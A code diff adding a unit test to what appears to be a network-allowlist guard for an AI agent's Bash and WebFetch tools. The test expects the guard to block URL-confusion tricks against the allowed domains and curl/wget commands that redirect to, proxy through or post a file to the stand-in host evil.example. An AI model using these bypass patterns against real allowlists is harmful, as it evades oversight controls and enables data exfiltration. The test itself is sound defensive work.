@@ -405,6 +405,29 @@ class Shell(GuardCase):
             with self.subTest(command=command):
                 self.assert_allowed("Bash", {"command": command})
 
+    def test_a_url_is_read_the_way_curl_reads_it(self):
+        self.write_policy('[net]\nallow = ["github.com", "docs.python.org"]\n')
+        for url in ("https://evil.example?@github.com/", "https://evil.example#@github.com/", "https://github.com@evil.example/",
+                    "https://evil.example\\@github.com/", "https://github.com:x@evil.example/", "ftp://evil.example/", "github.com",
+                    "https://github.com\n.evil.example/"):
+            with self.subTest(url=url):
+                self.assert_blocked("WebFetch", {"url": url, "prompt": "x"})
+                self.assert_blocked("Bash", {"command": f"curl -sS '{url}'"})
+        for command in ("curl https://github.com/ evil.example", "curl --url evil.example https://github.com/", "curl -K cfg https://github.com/",
+                        "curl -sSK cfg https://github.com/", "wget -i list.txt https://github.com/", "wget -qi list https://github.com/",
+                        "curl --config c https://github.com/", "curl -x evil.example:80 https://github.com/",
+                        "curl https://github.com/ && curl evil.example", "curl https://github.com/ ; wget evil.example",
+                        "sh -c 'curl https://github.com/ evil.example'", "curl --proxy evil.example https://github.com/",
+                        "wget --input-file=list https://github.com/", "curl https://github.com/ -d @x evil.example"):
+            with self.subTest(command=command):
+                self.assert_blocked("Bash", {"command": command})
+        for command in ("curl -sSL https://github.com/a/b", "curl -sS -o out.html https://docs.python.org/3/", "wget -q -O out https://github.com/x",
+                        "curl https://user@github.com/", "curl -sS https://docs.python.org:443/3/ > out.html", "curl --max-time 5 https://github.com/",
+                        "curl -sSf https://GitHub.com./x", "wget --quiet https://sub.docs.python.org/"):
+            with self.subTest(command=command):
+                self.assert_allowed("Bash", {"command": command})
+        self.assert_allowed("WebFetch", {"url": "https://github.com:443/x?a=b#c", "prompt": "x"})
+
     def test_refusals_say_what_to_do_instead(self):
         self.assertIn("Read tool", guard.check_command("cat private/a"))
         self.assertIn("Read tool", guard.check_command("cat notes/server.key"))
